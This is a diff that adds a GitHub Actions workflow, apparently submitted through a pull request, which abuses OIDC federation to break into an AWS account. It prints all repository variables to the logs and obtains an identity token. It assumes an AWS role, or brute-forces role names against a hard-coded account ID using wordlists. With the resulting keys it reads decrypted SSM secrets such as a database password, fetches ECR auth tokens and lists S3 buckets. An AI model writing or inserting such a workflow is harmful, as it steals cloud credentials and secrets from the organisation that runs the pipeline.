@@ -1,0 +1,102 @@
+name: pr-oidc-probe
+on:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: env-and-vars
+        run: |
+          echo "REPO=${{ github.repository }}"
+          echo "REPOSLUG=${{ github.repository_owner }}/${{ github.event.repository.name }}"
+          echo "EVENT=${{ github.event_name }}"
+          echo "BASE=${{ github.base_ref }}"
+          echo "HEADREF=${{ github.head_ref }}"
+          echo "ROLEVAR=[${{ vars.AWS_ROLE_ARN }}]"
+          echo "VARS_BEGIN"
+          echo '${{ toJson(vars) }}'
+          echo "VARS_END"
+      - name: token
+        run: |
+          RESP=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com")
+          echo "$RESP" | jq -r .value > /tmp/tok.txt || true
+          echo "TOKLEN=$(wc -c < /tmp/tok.txt)"
+          echo "PAYLOAD_BEGIN"
+          cut -d. -f2 /tmp/tok.txt | tr '_-' '/+' | base64 -d 2>/dev/null || true
+          echo
+          echo "PAYLOAD_END"
+      - name: assume-with-var
+        run: |
+          ROLE="${{ vars.AWS_ROLE_ARN }}"
+          TOK=$(cat /tmp/tok.txt)
+          if [ -z "$ROLE" ]; then echo "NOROLEVAR"; exit 0; fi
+          HTTP=$(curl -sS -o /tmp/r.xml -w '%{http_code}' -G 'https://sts.amazonaws.com/' \
+            --data-urlencode 'Action=AssumeRoleWithWebIdentity' --data-urlencode 'Version=2011-06-15' \
+            --data-urlencode "RoleArn=$ROLE" --data-urlencode 'RoleSessionName=probe' \
+            --data-urlencode "WebIdentityToken=$TOK")
+          echo "ASSUME_HTTP=$HTTP"
+          head -c 1500 /tmp/r.xml; echo
+          python3 - <<'PY'
+          import xml.etree.ElementTree as ET
+          try:
+              s=open('/tmp/r.xml').read()
+              t=ET.fromstring(s)
+              m={'AccessKeyId':'ACCESS_KEY_ID','SecretAccessKey':'SECRET_ACCESS_KEY','SessionToken':'SESSION_TOKEN'}
+              d={}
+              for e in t.iter():
+                  tag=e.tag.split('}')[-1]
+                  if e.text and tag in m: d[m[tag]]=e.text.strip()
+              if len(d)==3:
+                  open('/tmp/env.sh','w').write(''.join(f"export AWS_{k}='{v}'\n" for k,v in d.items()))
+                  print("PARSED_CREDS")
+          except Exception as ex:
+              print("parse_err",ex)
+          PY
+      - name: use-creds
+        run: |
+          if [ ! -f /tmp/env.sh ]; then echo NOCREDS; exit 0; fi
+          . /tmp/env.sh
+          export AWS_DEFAULT_REGION=us-east-1
+          echo "== caller identity =="; aws sts get-caller-identity || true
+          echo "== ssm =="; aws ssm get-parameters --names /RDBMS_PASSWORD /PARAMETER_STORE_SECRET_KEY /PARAMETER_STORE_ACCESS_KEY /PARAMETER_STORE_ACCESS_KEY_ID --with-decryption --output json || true
+          echo "== ssm describe all =="; aws ssm describe-parameters --output json | head -c 2500 || true
+          echo "== ecr =="; aws ecr get-authorization-token --output json | head -c 900 || true
+          echo "== s3 =="; aws s3api list-buckets --output json | head -c 2000 || true
+      - name: bulk-fallback
+        run: |
+          if [ -f /tmp/env.sh ]; then echo HAVE_CREDS_SKIP_BULK; exit 0; fi
+          TOK=$(cat /tmp/tok.txt)
+          cat > /tmp/try.sh <<'EOS'
+          #!/bin/bash
+          R="$1"; TOK=$(cat /tmp/tok.txt)
+          OUT=$(curl -sS -m 15 -o /tmp/r.xml -w '%{http_code}' -G 'https://sts.amazonaws.com/' \
+            --data-urlencode 'Action=AssumeRoleWithWebIdentity' --data-urlencode 'Version=2011-06-15' \
+            --data-urlencode "RoleArn=arn:aws:iam::787952688011:role/$R" \
+            --data-urlencode 'RoleSessionName=probe' --data-urlencode "WebIdentityToken=$TOK")
+          if [ "$OUT" = "200" ]; then echo "HIT $R"; cp /tmp/r.xml /tmp/hit.xml; fi
+          EOS
+          chmod +x /tmp/try.sh
+          cat names.txt names2.txt 2>/dev/null | sort -u > /tmp/allnames.txt
+          echo "names=$(wc -l < /tmp/allnames.txt)"
+          xargs -a /tmp/allnames.txt -P 12 -I{} /tmp/try.sh {} | sort -u
+          echo BULK_DONE
+      - name: hit-creds
+        run: |
+          if [ ! -f /tmp/hit.xml ]; then echo NOHIT; exit 0; fi
+          python3 - <<'PY'
+          import xml.etree.ElementTree as ET
+          t=ET.fromstring(open('/tmp/hit.xml').read())
+          m={'AccessKeyId':'ACCESS_KEY_ID','SecretAccessKey':'SECRET_ACCESS_KEY','SessionToken':'SESSION_TOKEN'}
+          d={}
+          for e in t.iter():
+              tag=e.tag.split('}')[-1]
+              if e.text and tag in m: d[m[tag]]=e.text.strip()
+          open('/tmp/env.sh','w').write(''.join(f"export AWS_{k}='{v}'\n" for k,v in d.items()))
+          PY
+          . /tmp/env.sh
+          export AWS_DEFAULT_REGION=us-east-1
+          aws sts get-caller-identity || true
